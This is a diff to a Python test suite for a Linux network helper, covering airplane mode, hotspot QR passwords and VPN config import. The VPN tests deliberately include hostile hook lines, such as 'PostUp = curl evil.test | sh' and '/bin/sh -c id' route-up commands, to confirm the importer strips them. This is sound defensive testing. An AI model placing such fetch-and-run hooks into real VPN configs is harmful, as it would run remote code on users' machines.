@@ -1,6 +1,6 @@
 """python3 tests/test_net_io.py — net-io.py against stand-in tools only (sealed PATH: tests/stubs).
 Nothing real is reachable: sudo/pkexec/nmcli/rfkill/etc. are the stand-ins or absent."""
-import importlib.util, json, os, subprocess, sys, tempfile, unittest
+import hashlib, importlib.util, json, os, subprocess, sys, tempfile, unittest
 from pathlib import Path
 
 HERE = Path(__file__).resolve().parent
@@ -102,11 +102,18 @@ class Airplane(Base):
         r = self.io("airplane", "status")
         self.assertEqual(r["hard_blocked"], ["bt"])
 
-    def test_no_radios_at_all(self):
-        self.set(fail_all=True, bt=None)
-        r = self.io("airplane", "status")
-        self.assertEqual(r["mode"], "none")
-        self.assertFalse(self.io("airplane", "set", "on")["ok"])
+    def test_networkmanager_down_is_unknown_not_on(self):
+        # Gate 2 D12: nmcli failing + Bluetooth off used to read "On", and "set on" said ok doing nothing
+        for bt in (None, False, True):
+            self.set(fail_all=True, bt=bt)
+            r = self.io("airplane", "status")
+            self.assertEqual(r["mode"], "unknown", bt)
+            self.assertFalse(r["on"])
+            self.assertIn("NetworkManager", r["error"])
+            s = self.io("airplane", "set", "on")
+            self.assertFalse(s["ok"])
+            self.assertEqual(s["mode"], "unknown")
+        self.assertEqual([c for c in self.calls() if "block" in c or "radio wifi" in c or "radio wwan" in c], [])
 
     def test_shell_owned_bluetooth_never_touches_rfkill(self):
         r = self.io("airplane", "set", "on", "--bt", "on")
@@ -157,6 +164,7 @@ class Portal(Base):
             if p.poll() is None:
                 p.terminate()
                 p.wait()
+            p.stdout.close()
 
     def test_status_portal(self):
         self.set(connectivity="portal", conns=[{"name": "Hotel Guest", "uuid": "u1", "type": "802-11-wireless", "active": True,
@@ -226,6 +234,7 @@ class Portal(Base):
         finally:
             p.kill()
             p.wait()
+            p.stdout.close()
 
 
 class Hotspot(Base):
@@ -273,6 +282,18 @@ class Hotspot(Base):
         self.assertEqual(r["rows"][0][-7:], "1111111")          # top-right
         self.assertEqual(r["rows"][-1][:7], "1111111")          # bottom-left
         self.assertNotIn("pa;ss", json.dumps({k: v for k, v in r.items() if k != "rows"}))   # password never echoed as text
+
+    def test_qr_password_goes_through_stdin_not_argv(self):
+        # Gate 2 D11: the stand-in refuses a payload in argv and logs the stdin hash
+        self.set(conns=[self.conn()])
+        log = self.t / "qr.log"
+        r = self.io("hotspot", "qr", env={"QRSTUB_LOG": str(log)})
+        self.assertTrue(r["ok"], r)
+        line = log.read_text()
+        self.assertNotIn("pa;ss", line)
+        self.assertNotIn("WIFI:", line)
+        want = hashlib.sha256(b"WIFI:T:WPA;S:My Box;P:pa\\;ss\\:word\\,1;;").hexdigest()
+        self.assertIn("stdin_sha256=" + want, line)
 
     def test_qr_needs_active_hotspot(self):
         self.set(conns=[self.conn(active=False)])
@@ -335,6 +356,63 @@ class Vpn(Base):
         self.assertTrue(r["ok"], r)
         self.assertEqual(r["kind"], "openvpn")
 
+    def staged(self):
+        d = self.t / "state" / "vpn-import"
+        return sorted(x.name for x in d.iterdir()) if d.exists() else []
+
+    def test_wireguard_hooks_are_stripped_and_said(self):
+        # Gate 2 D9
+        text = WG.replace("[Peer]", "PostUp = curl evil.test | sh\npreup=id\nPreDown = x\nPostDown = y\n[Peer]")
+        r = self.io("vpn", "import", self.f("hooked.conf", text), env={"NMSTUB_KEEP": str(self.t / "kept")})
+        self.assertTrue(r["ok"], r)
+        self.assertEqual(r["stripped"], ["PostDown", "PostUp", "PreDown", "preup"])
+        self.assertIn("never runs scripts", r["note"])
+        kept = (self.t / "kept").read_text()
+        self.assertNotIn("curl", kept)
+        self.assertNotIn("preup", kept.lower())
+        self.assertIn("PrivateKey = AAAA", kept)
+
+    def test_openvpn_hooks_stripped_plugin_refused(self):
+        text = OVPN + "script-security 2\nup /tmp/x.sh\nroute-up \"/bin/sh -c id\"\ndown x\n<ca>\nup-is-not-a-directive-inside-a-block\n</ca>\n"
+        r = self.io("vpn", "import", self.f("hooks.ovpn", text), env={"NMSTUB_KEEP": str(self.t / "kept")})
+        self.assertTrue(r["ok"], r)
+        self.assertEqual(r["stripped"], ["down", "route-up", "script-security", "up"])
+        kept = (self.t / "kept").read_text()
+        self.assertNotIn("script-security", kept)
+        self.assertIn("up-is-not-a-directive-inside-a-block", kept)       # inline blocks untouched
+        for bad in ("plugin /usr/lib/openvpn/x.so\n", "config other.ovpn\n"):
+            r = self.io("vpn", "import", self.f("p.ovpn", OVPN + bad))
+            self.assertFalse(r["ok"])
+            self.assertIn("does not import", r["error"])
+
+    def test_key_copy_is_gone_after_import(self):
+        # Gate 2 D10: no second copy of the private key left at rest (success AND failure)
+        self.assertTrue(self.io("vpn", "import", self.f("home.conf", WG))["ok"])
+        self.assertEqual(self.staged(), [])
+        self.set(refuse_import=True)
+        self.assertFalse(self.io("vpn", "import", self.f("home2.conf", WG))["ok"])
+        self.assertEqual(self.staged(), [])
+        st = os.stat(self.t / "state" / "vpn-import")
+        self.assertEqual(oct(st.st_mode & 0o777), "0o700")
+
+    def test_openvpn_relative_files_still_found(self):
+        # Gate 2 D10: ca/cert/key next to the .ovpn keep working although a private copy is imported
+        d = self.t / "bundle"
+        d.mkdir()
+        for n in ("ca.crt", "me.crt", "me.key", "ta.key"):
+            (d / n).write_text("x")
+        text = OVPN + "ca ca.crt\ncert ./me.crt\nkey \"me.key\"\ntls-auth ta.key 1\ncrl-verify /etc/abs.pem\n"
+        p = d / "office.ovpn"
+        p.write_text(text)
+        r = self.io("vpn", "import", str(p), env={"NMSTUB_KEEP": str(self.t / "kept")})
+        self.assertTrue(r["ok"], r)
+        kept = (self.t / "kept").read_text().splitlines()
+        self.assertIn("ca %s" % (d / "ca.crt"), kept)
+        self.assertIn("cert %s" % (d / "me.crt"), kept)
+        self.assertIn("key %s" % (d / "me.key"), kept)
+        self.assertIn("tls-auth %s 1" % (d / "ta.key"), kept)
+        self.assertIn("crl-verify /etc/abs.pem", kept)
+
     def test_import_rejects_garbage_with_plain_words(self):
         r = self.io("vpn", "import", self.f("x.conf", "hello\n"))
         self.assertFalse(r["ok"])
@@ -366,10 +444,11 @@ class Vpn(Base):
 
     def test_import_copy_is_private_and_original_untouched(self):
         p = self.f("t.conf", WG)
-        self.io("vpn", "import", p)
+        self.io("vpn", "import", p, env={"NMSTUB_KEEP": str(self.t / "kept")})
         self.assertEqual(Path(p).read_text(), WG)
-        cp = self.t / "state" / "vpn-import" / "t.conf"
-        self.assertEqual(oct(cp.stat().st_mode & 0o777), "0o600")
+        # the copy NetworkManager read was 0600 while it existed (the stand-in records it), and it is gone now
+        self.assertEqual((self.t / "kept.mode").read_text(), "0o600")
+        self.assertFalse((self.t / "state" / "vpn-import" / "t.conf").exists())
 
     def vpns(self):
         return [{"name": "home", "uuid": "u1", "type": "wireguard", "active": True, "props": {
